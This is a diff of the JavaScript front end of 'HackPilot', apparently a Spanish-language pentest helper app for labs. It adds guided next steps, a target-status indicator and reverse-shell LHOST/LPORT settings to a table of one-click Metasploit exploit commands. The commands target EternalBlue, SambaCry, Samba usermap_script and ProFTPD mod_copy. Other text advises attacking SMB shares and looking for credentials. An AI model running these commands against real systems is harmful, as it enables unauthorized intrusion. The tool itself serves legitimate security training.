@@ -62,7 +62,7 @@ function runCmd(v){
 // ---- puente backend → UI ----
 window.hpOn = function(event, p){
   if(event==='line'){ termLine(p.t==='cmd'?'cmd':(p.t==='err'?'err':'out'), p.t==='cmd'?('$ '+p.s):p.s); if(p.t!=='cmd') reactToLine(p.s); }
-  else if(event==='done'){ setRunning(false); if(p.code===0) termLine('ok','✓ completado correctamente (exit 0)'); else termLine('err','✗ terminó con error (exit '+p.code+') — revisa la salida de arriba'); }
+  else if(event==='done'){ setRunning(false); if(p.code===0) termLine('ok','✓ completado correctamente (exit 0)'); else termLine('err','✗ terminó con error (exit '+p.code+') — revisa la salida de arriba'); updateStatus(); }
   else if(event==='cwd'){ UI.cwd=p; ps.textContent=promptStr(); }
   else if(event==='clear'){ body.innerHTML=''; }
   else if(event==='service'){ addService(p.port,p.svc); }
@@ -144,7 +144,7 @@ $('#btn-fijar').onclick=()=>{
   $('#st-ip').textContent=ip||'sin objetivo';
   if(hasBackend()) api().set_target(name,ip,dom).then(st=>{ if(st&&st.cwd){UI.cwd=st.cwd;ps.textContent=promptStr();} loadNotes(); });
   else { UI.cwd= name? ('~/hackpilot/'+name): '~'; ps.textContent=promptStr(); }
-  refreshPhases(); refreshProgress(); saveSession();
+  refreshPhases(); refreshProgress(); saveSession(); updateStatus();
 };
 
 // ---- acciones rápidas ----
@@ -199,6 +199,13 @@ function shareInfo(name){
   if(n==='netlogon'||n==='sysvol') return ['Share de dominio (Active Directory). Puede tener scripts o GPO con credenciales en texto; muy interesante en entornos Windows.','jugoso'];
   return ['Share personalizado (lo creó el admin). Conéctate y revísalo: puede tener documentos, config o credenciales.','medio'];
 }
+function ssQuery(label){
+  // deja solo producto + versión para searchsploit (quita 21/ftp, tcp, nombres de protocolo…)
+  return String(label||'')
+    .replace(/\b\d+\/\w+\b/g,'')
+    .replace(/\b(tcp|udp|ftp|ssh|http|https|smb|netbios-ssn|microsoft-ds|rpcbind|nfs|mysql|mssql|ldap|rdp|winrm|redis|telnet|smtp|pop3|imap)\b/gi,'')
+    .replace(/[()]/g,' ').replace(/\s+/g,' ').trim();
+}
 function renderIntel(){
   const box=$('#gv-desc'); const p=UI.intel;
   if(!p){ box.innerHTML='<span class="muted">Aún no hay análisis. Fija el objetivo y pulsa <b style="color:var(--green)">⚡ Analizar</b> (arriba). HackPilot corre el recon y te identifica puertos, versiones, exploits, shares, mounts y <b>cómo atacarlos</b>.</span>'; return; }
@@ -210,7 +217,7 @@ function renderIntel(){
   box.appendChild(s1);
   // exploits (con botón buscar)
   const s2=sect('<i class="ti ti-bug" style="color:var(--amber)"></i> Exploits sugeridos (searchsploit)');
-  if(p.exploits.length){ p.exploits.forEach(e=>{ const r=el('<div style="padding:6px 0;border-bottom:1px solid #15202f"></div>'); r.appendChild(el('<div><b style="color:var(--amber)">'+esc(e.service)+'</b> — '+e.count+' exploit(s)</div>')); if(e.top&&e.top.length) r.appendChild(el('<div class="muted" style="font-size:11px">'+e.top.map(esc).join('<br>')+'</div>')); const b=mkBtn('Buscar en searchsploit','var(--amber)','#5e3f12'); b.onclick=()=>{ runAction('searchsploit '+e.service); goTerm(); }; const ln=el('<div class="act-line" style="margin-top:5px"></div>'); ln.appendChild(b); r.appendChild(ln); s2.appendChild(r); }); } else s2.insertAdjacentHTML('beforeend','<span class="muted">sin exploits conocidos para las versiones detectadas</span>');
+  if(p.exploits.length){ p.exploits.forEach(e=>{ const r=el('<div style="padding:6px 0;border-bottom:1px solid #15202f"></div>'); r.appendChild(el('<div><b style="color:var(--amber)">'+esc(e.service)+'</b> — '+e.count+' exploit(s)</div>')); if(e.top&&e.top.length) r.appendChild(el('<div class="muted" style="font-size:11px">'+e.top.map(esc).join('<br>')+'</div>')); const b=mkBtn('Buscar en searchsploit','var(--amber)','#5e3f12'); b.onclick=()=>{ runAction('searchsploit '+(ssQuery(e.service)||e.service)); goTerm(); }; const ln=el('<div class="act-line" style="margin-top:5px"></div>'); ln.appendChild(b); r.appendChild(ln); s2.appendChild(r); }); } else s2.insertAdjacentHTML('beforeend','<span class="muted">sin exploits conocidos para las versiones detectadas</span>');
   box.appendChild(s2);
   // shares SMB -> cómo atacarlos
   const s3=sect('<i class="ti ti-folder-share"></i> Shares SMB — cómo atacarlos');
@@ -239,7 +246,13 @@ function renderIntel(){
   }); } else s4.insertAdjacentHTML('beforeend','<span class="muted">—</span>');
   box.appendChild(s4);
   // siguiente paso
-  const s5=sect('<i class="ti ti-arrow-guide" style="color:var(--green)"></i> Siguiente paso'); s5.insertAdjacentHTML('beforeend', (p.next||[]).map(n=>'<div style="padding:3px 0">→ '+esc(n)+'</div>').join('')||'<span class="muted">—</span>'); box.appendChild(s5);
+  const s5=sect('<i class="ti ti-arrow-guide" style="color:var(--green)"></i> Siguiente paso — guiado');
+  const seen=new Set(), acts=[];
+  detectedKinds().forEach(k=>(SVC_SUGG[k]||[]).forEach(a=>{ if(seen.has(a[1]))return; seen.add(a[1]); acts.push(a); }));
+  if(acts.length){ s5.insertAdjacentHTML('beforeend','<p class="sharenote" style="margin:0 0 6px">Pulsa para ejecutar el paso. En modo Aprendizaje cada botón explica qué hace.</p>'); s5.appendChild(actRow(acts,{color:'var(--green)',border:'#1c5a3e',focusTerm:true})); }
+  if((p.next||[]).length){ s5.insertAdjacentHTML('beforeend','<div style="margin-top:8px">'+(p.next).map(n=>'<div class="muted" style="font-size:11px;padding:2px 0">→ '+esc(n)+'</div>').join('')+'</div>'); }
+  if(!acts.length && !(p.next||[]).length) s5.insertAdjacentHTML('beforeend','<span class="muted">—</span>');
+  box.appendChild(s5);
 }
 function renderDoctor(){
   const box=$('#gv-desc');
@@ -478,8 +491,8 @@ function runAction(raw){
 }
 function mkBtn(label,color,border){ const b=el('<button class="btn"><i class="ti ti-player-play" style="font-size:12px;vertical-align:-1px"></i> '+esc(label)+'</button>'); b.style.color=color; b.style.borderColor=border; return b; }
 function actRow(list,opts){
-  opts=opts||{}; const row=document.createElement('div'); row.className='act-row';
-  const learn = UI.level==='aprendizaje';
+  opts=opts||{}; const learn = UI.level==='aprendizaje';
+  const row=document.createElement('div'); row.className='act-row'+(learn?' learn':'');
   list.forEach(a=>{
     const cell=document.createElement('div'); cell.className='act-cell';
     const line=document.createElement('div'); line.className='act-line';
@@ -494,7 +507,10 @@ function actRow(list,opts){
 }
 function buildActions(v, box, opts){
   opts=opts||{};
-  const base=ACTIONS[v]||[], ctx=contextActions(v);
+  const base=ACTIONS[v]||[];
+  // las sugerencias "según lo detectado" solo se muestran si se piden (p.ej. panel de fase),
+  // para no repetir el bloque en todas las secciones.
+  const ctx = opts.withContext ? contextActions(v) : [];
   if(!base.length && !ctx.length){ if(opts.emptyMsg){ const p=el('<p class="muted" style="margin-top:8px"></p>'); p.textContent=opts.emptyMsg; box.appendChild(p);} return; }
   const wrap=document.createElement('div'); wrap.className='acts';
   if(ctx.length){
@@ -502,10 +518,10 @@ function buildActions(v, box, opts){
     wrap.appendChild(actRow(ctx,{color:'var(--green)',border:'#1c5a3e',focusTerm:true}));
   }
   if(base.length){
-    wrap.appendChild(el('<div class="sugg-h" style="margin-top:14px"><i class="ti ti-list"></i> Catálogo</div>'));
+    if(ctx.length) wrap.appendChild(el('<div class="sugg-h" style="margin-top:14px"><i class="ti ti-list"></i> Catálogo</div>'));
     wrap.appendChild(actRow(base,{color:'var(--cyan)',border:'var(--line)',edit:true}));
   }
-  wrap.appendChild(el('<p class="muted" style="margin-top:10px;font-size:11px">▶ ejecuta al instante · ✎ edítalo antes en la terminal. '+(UI.level==='aprendizaje'?'Modo aprendizaje: cada acción trae su explicación.':'Las sugerencias verdes cambian según lo detectado.')+'</p>'));
+  wrap.appendChild(el('<p class="muted" style="margin-top:10px;font-size:11px">▶ ejecuta al instante · ✎ edítalo antes en la terminal.'+(UI.level==='aprendizaje'?' Modo aprendizaje: cada acción trae su explicación.':'')+'</p>'));
   box.appendChild(wrap);
 }
 function renderActions(v){ if(v==='doctor'){ renderDoctor(); return; } buildActions(v, $('#gv-desc')); }
@@ -550,18 +566,18 @@ function renderSessions(){
 function openSession(key){ if(!(hasBackend()&&api().load_session)) return; api().load_session(key).then(r=>{ if(r&&r.ok&&r.session){ restoreSession(r.session); termLine('m','• sesión abierta: '+(r.session.name||r.session.ip)); goSection('dashboard'); } else termLine('err','• no se pudo abrir la sesión'); }); }
 // CVEs conocidos explotables -> cómo probarlos / el camino
 const CURATED={
-  'CVE-2015-3306':{name:'ProFTPD 1.3.5 mod_copy (RCE)',acts:[['Metasploit','msfconsole -q -x "use exploit/unix/ftp/proftpd_modcopy_exec; set RHOSTS {IP}; set SITEPATH /var/www/html; run"'],['Buscar exploit','searchsploit proftpd 1.3.5'],['Vía manual (mod_copy)','nc {IP} 21   # luego: SITE CPFR /ruta  y  SITE CPTO /destino']]},
-  'PROFTPD_MOD_COPY':{name:'ProFTPD mod_copy (RCE)',acts:[['Metasploit','msfconsole -q -x "use exploit/unix/ftp/proftpd_modcopy_exec; set RHOSTS {IP}; set SITEPATH /var/www/html; run"'],['Vía manual','nc {IP} 21   # SITE CPFR /ruta ; SITE CPTO /destino']]},
-  'CVE-2017-7494':{name:'Samba is_known_pipename / SambaCry (RCE)',acts:[['Metasploit','msfconsole -q -x "use exploit/linux/samba/is_known_pipename; set RHOSTS {IP}; run"']]},
-  'SAMBA_IS_KNOWN_PIPENAME':{name:'Samba is_known_pipename / SambaCry (RCE)',acts:[['Metasploit','msfconsole -q -x "use exploit/linux/samba/is_known_pipename; set RHOSTS {IP}; run"']]},
-  'CVE-2007-2447':{name:'Samba usermap_script (RCE)',acts:[['Metasploit','msfconsole -q -x "use exploit/multi/samba/usermap_script; set RHOSTS {IP}; run"']]},
+  'CVE-2015-3306':{name:'ProFTPD 1.3.5 mod_copy (RCE)',acts:[['Metasploit','msfconsole -q -x "use exploit/unix/ftp/proftpd_modcopy_exec; set RHOSTS {IP}; set SITEPATH /var/www/html; set LHOST {LHOST}; set LPORT 4444; run"'],['Buscar exploit','searchsploit proftpd 1.3.5'],['Vía manual (mod_copy)','nc {IP} 21   # luego: SITE CPFR /ruta  y  SITE CPTO /destino']]},
+  'PROFTPD_MOD_COPY':{name:'ProFTPD mod_copy (RCE)',acts:[['Metasploit','msfconsole -q -x "use exploit/unix/ftp/proftpd_modcopy_exec; set RHOSTS {IP}; set SITEPATH /var/www/html; set LHOST {LHOST}; set LPORT 4444; run"'],['Vía manual','nc {IP} 21   # SITE CPFR /ruta ; SITE CPTO /destino']]},
+  'CVE-2017-7494':{name:'Samba is_known_pipename / SambaCry (RCE)',acts:[['Metasploit','msfconsole -q -x "use exploit/linux/samba/is_known_pipename; set RHOSTS {IP}; set LHOST {LHOST}; set LPORT 4444; run"']]},
+  'SAMBA_IS_KNOWN_PIPENAME':{name:'Samba is_known_pipename / SambaCry (RCE)',acts:[['Metasploit','msfconsole -q -x "use exploit/linux/samba/is_known_pipename; set RHOSTS {IP}; set LHOST {LHOST}; set LPORT 4444; run"']]},
+  'CVE-2007-2447':{name:'Samba usermap_script (RCE)',acts:[['Metasploit','msfconsole -q -x "use exploit/multi/samba/usermap_script; set RHOSTS {IP}; set LHOST {LHOST}; set LPORT 4444; run"']]},
   'CVE-2018-16763':{name:'Fuel CMS 1.4 (RCE)',acts:[['Buscar exploit','searchsploit fuel cms 1.4']]},
   'CVE-2021-3156':{name:'sudo Baron Samedit (LPE)',acts:[['¿Versión vulnerable?','sudo --version | head -1'],['Buscar exploit','searchsploit sudo baron samedit']]},
   'CVE-2021-4034':{name:'PwnKit pkexec (LPE)',acts:[['Buscar exploit','searchsploit pwnkit']]},
   'CVE-2016-5195':{name:'Dirty COW (LPE)',acts:[['Buscar exploit','searchsploit dirty cow']]},
   'CVE-2014-6271':{name:'Shellshock (RCE)',acts:[['Buscar exploit','searchsploit shellshock']]},
   'CVE-2021-41773':{name:'Apache 2.4.49 path traversal (RCE)',acts:[['Buscar exploit','searchsploit apache 2.4.49']]},
-  'CVE-2017-0144':{name:'EternalBlue MS17-010 (RCE)',acts:[['Metasploit','msfconsole -q -x "use exploit/windows/smb/ms17_010_eternalblue; set RHOSTS {IP}; run"']]},
+  'CVE-2017-0144':{name:'EternalBlue MS17-010 (RCE)',acts:[['Metasploit','msfconsole -q -x "use exploit/windows/smb/ms17_010_eternalblue; set RHOSTS {IP}; set LHOST {LHOST}; set LPORT 4444; run"']]},
 };
 function vulnSev(cvss){ return cvss>=9?'crit':cvss>=7?'alto':'medio'; }
 function renderVulns(){
@@ -577,8 +593,9 @@ function renderVulns(){
         const row=el('<div class="vuln-row"></div>');
         row.appendChild(el('<span class="sev '+vulnSev(v.cvss)+'">'+v.cvss.toFixed(1)+'</span>'));
         row.appendChild(el('<span class="vuln-id">'+(v.exploit?'★ ':'')+esc(v.id)+(cur?(' — '+esc(cur.name)):'')+'</span>'));
-        if(cur){ cur.acts.forEach(a=>{ const b=mkBtn(a[0].length>18?'Probar':a[0],'var(--green)','#1c5a3e'); b.title=a[0]; b.onclick=()=>{ runAction(a[1]); goTerm(); }; row.appendChild(b); }); }
-        else if(v.exploit){ const b=mkBtn('Buscar','var(--cyan)','var(--line)'); b.onclick=()=>{ runAction('searchsploit '+g.service.split(' ').slice(0,2).join(' ')); goTerm(); }; row.appendChild(b); }
+        if(cur){ cur.acts.forEach(a=>{ const b=mkBtn(a[0].length>18?'Probar':a[0],'var(--green)','#1c5a3e'); b.title=a[0]; b.onclick=()=>{ runAction(a[1]); goTerm(); }; row.appendChild(b);
+          const e2=el('<button class="btn" title="editar (RHOST/LHOST ya puestos) antes de ejecutar"><i class="ti ti-pencil"></i></button>'); e2.style.color='var(--muted)'; e2.style.borderColor='var(--line)'; e2.style.padding='6px 8px'; e2.onclick=()=>{ cmdIn.value=subCmd(a[1]); cmdIn.focus(); }; row.appendChild(e2); }); }
+        else if(v.exploit){ const b=mkBtn('Buscar','var(--cyan)','var(--line)'); b.onclick=()=>{ runAction('searchsploit '+(ssQuery(g.service)||g.service)); goTerm(); }; row.appendChild(b); }
         pan.appendChild(row);
       });
       box.appendChild(pan);
@@ -618,7 +635,24 @@ document.querySelectorAll('#tabs .tab').forEach(t=>t.onclick=()=>{ document.quer
 document.querySelectorAll('.termtab').forEach(t=>t.onclick=()=>{ if(t.id==='tt-clear'){ body.innerHTML=''; return; } if(t.dataset.go){ goSection(t.dataset.go); return; } document.querySelectorAll('.termtab').forEach(x=>x.classList.remove('active')); t.classList.add('active'); });
 // refrescar: sysinfo + re-parsear nmap
 const rbtn=document.getElementById('btn-refresh');
-if(rbtn) rbtn.onclick=()=>{ if(hasBackend()){ api().sysinfo().then(p=>window.hpOn('sysinfo',p)); api().parse_nmap(false); api().get_findings().then(fs=>{(fs||[]).forEach(f=>window.hpOn('finding',f));}); } termLine('m','• actualizado'); };
+if(rbtn) rbtn.onclick=()=>{ if(hasBackend()){ api().sysinfo().then(p=>window.hpOn('sysinfo',p)); api().parse_nmap(false); api().get_findings().then(fs=>{(fs||[]).forEach(f=>window.hpOn('finding',f));}); } updateStatus(); termLine('m','• actualizado'); };
+
+// ---- indicador real de estado (objetivo responde / NFS montado / sudo) ----
+function renderStatus(s){
+  if(!s) return;
+  const on=$('#t-online'), conn=$('#st-conn'), mnt=$('#st-mounts');
+  if(on){ on.style.background='transparent'; on.style.border='none'; on.style.padding='0';
+    if(!s.target){ on.textContent='○ sin objetivo'; on.style.color='var(--muted)'; }
+    else if(s.reachable===true){ on.textContent='● objetivo en línea'; on.style.color='var(--green)'; }
+    else if(s.reachable===false){ on.textContent='● no responde'; on.style.color='var(--red)'; }
+    else { on.textContent='● objetivo fijado'; on.style.color='var(--amber)'; } }
+  if(conn){ if(s.reachable===true){ conn.textContent='● objetivo en línea'; conn.style.color='var(--green)'; }
+    else if(s.reachable===false){ conn.textContent='● no responde'; conn.style.color='var(--red)'; }
+    else { conn.textContent='● sin objetivo'; conn.style.color='var(--muted)'; } }
+  if(mnt){ const parts=[]; if(s.mounts) parts.push('NFS: '+s.mounts+' montado'+(s.mounts>1?'s':'')); if(s.sudo) parts.push('sudo ✓'); mnt.textContent=parts.length?('· '+parts.join(' · ')):''; }
+}
+function updateStatus(){ if(hasBackend()&&api().status) api().status().then(renderStatus); }
+setInterval(updateStatus, 15000);
 
 // ---- reloj ----
 let s=0; setInterval(()=>{ s++; const h=String(Math.floor(s/3600)).padStart(2,'0'),m=String(Math.floor(s%3600/60)).padStart(2,'0'),x=String(s%60).padStart(2,'0'); $('#t-clock').textContent=`${h}:${m}:${x}`; },1000);
@@ -666,7 +700,7 @@ function openPhasePanel(ph){
   const head=el('<div class="sugg-h"><i class="ti ti-player-play" style="color:var(--cyan)"></i> '+PH_NAME[ph]+' — acciones <span class="ttl-r">abrir sección ↗</span></div>');
   head.querySelector('.ttl-r').onclick=()=>goSection(view);
   pan.appendChild(head);
-  buildActions(view, pan, {emptyMsg:'Aún no hay nada detectado para esta fase. Fija el objetivo y pulsa Analizar; las sugerencias aparecerán aquí.'});
+  buildActions(view, pan, {withContext:true, emptyMsg:'Aún no hay nada detectado para esta fase. Fija el objetivo y pulsa Analizar; las sugerencias aparecerán aquí.'});
 }
 document.querySelectorAll('.flow .step').forEach(s=>{ s.style.cursor='pointer'; s.title='Ver acciones de esta fase'; s.onclick=()=>openPhasePanel(s.dataset.ph); });
 
@@ -724,6 +758,6 @@ termLine('m','✓ HackPilot v0.8.1 cargado — zoom A-/A+ (el % cambia arriba), 
 window.addEventListener('pywebviewready', ()=>{
   api().get_state().then(st=>{ if(st){ if(st.cwd){UI.cwd=st.cwd;ps.textContent=promptStr();} if(st.lhost){UI.lhost=st.lhost;} } });
   // restaurar la última sesión (el objetivo no se pierde al reabrir)
-  if(api().last_session){ api().last_session().then(p=>{ if(p){ restoreSession(p); termLine('m','• sesión anterior restaurada: '+(p.name||p.ip||'')); } else loadNotes(); }); }
-  else loadNotes();
+  if(api().last_session){ api().last_session().then(p=>{ if(p){ restoreSession(p); termLine('m','• sesión anterior restaurada: '+(p.name||p.ip||'')); } else loadNotes(); updateStatus(); }); }
+  else { loadNotes(); updateStatus(); }
 });
